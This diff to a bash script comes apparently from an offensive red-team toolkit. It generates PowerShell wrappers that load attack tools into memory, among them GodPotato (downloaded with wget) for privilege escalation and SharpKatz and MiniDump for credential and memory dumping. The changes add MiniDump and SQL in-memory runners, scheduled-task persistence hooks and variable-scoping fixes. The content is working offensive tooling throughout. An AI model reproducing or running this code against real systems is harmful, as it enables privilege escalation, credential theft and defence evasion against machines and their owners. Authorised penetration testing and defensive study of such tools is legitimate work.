@@ -68,6 +68,7 @@ create_powershell_assembly() {
     fi
     local payload_file="$encoded_payload_output"
     binary_name=$(basename "$payload_file")
+    binary_name="${binary_name%.*}"
     echo "Creating PowerShell assembly for $binary_name"
     local target_ps_file="run_assembly_$binary_name.ps1"
     echo "Creating PowerShell assembly for $encoded_payload_output"
@@ -101,8 +102,10 @@ perform_god_potato_powershell() {
         echo "Downloading GodPotato..." >> $trail_log
         wget "$god_potato_url" -O god_potato.exe >> $trail_log
     fi
+    local binary_name
     payload_file="god_potato.exe"
     create_powershell_assembly
+    local god_potato_binary_name=$binary_name
     local download_god_potato="$output_cmd"
     if [[ -z $cmd  ]]; then
         create_windows_scheduled_task_powershell
@@ -110,8 +113,9 @@ perform_god_potato_powershell() {
         cmd=$(encode_powershell "$output_cmd")
     fi
     echo "$download_god_potato"
-    echo "Initialize-Assembly-$binary_name"
-    run_powershell_assembly_cmd "-cmd \"$cmd\""
+    echo "Initialize-Assembly-$god_potato_binary_name"
+    binary_name="$god_potato_binary_name"
+    run_powershell_assembly_cmd "-cmd \"$cmd\" "
 }
 
 run_sharpkatz_powershell() {
@@ -120,4 +124,39 @@ run_sharpkatz_powershell() {
     create_powershell_assembly
     echo "Initialize-Assembly-$binary_name"
 
+}
+
+run_minidump_powershell() {
+    build_minidump
+    local payload_file="$target_build_dir/MiniDump.exe"
+    local command
+    create_powershell_assembly
+    command+="$output_cmd"
+    command+="Initialize-Assembly-$binary_name;"
+    command+="Invoke-InMemory-$binary_name;"
+    echo "$command"
+    output_cmd="$command"
+}
+
+run_sql_powershell() {
+    download_sql_program
+    local payload_file="$target_build_dir/SQL.exe"
+    local command
+    create_powershell_assembly
+    command+="$output_cmd"
+    command+="Initialize-Assembly-$binary_name;"
+    command+="Invoke-InMemory-$binary_name;"
+    echo "$command"
+    output_cmd="$command"
+
+}
+
+get_sql_powershell_command() {
+    local server="$1"
+    local database="$2"
+    local sql_cmd="$3"
+    sql_cmd=$(minimize_script "$sql_cmd")
+    sql_cmd=$(escape_double_quotes "$sql_cmd")
+    sql_cmd=$(trim "$sql_cmd")
+    echo "Invoke-InMemory-SQL -Arguments '$server $database \"$sql_cmd\"'"
 }
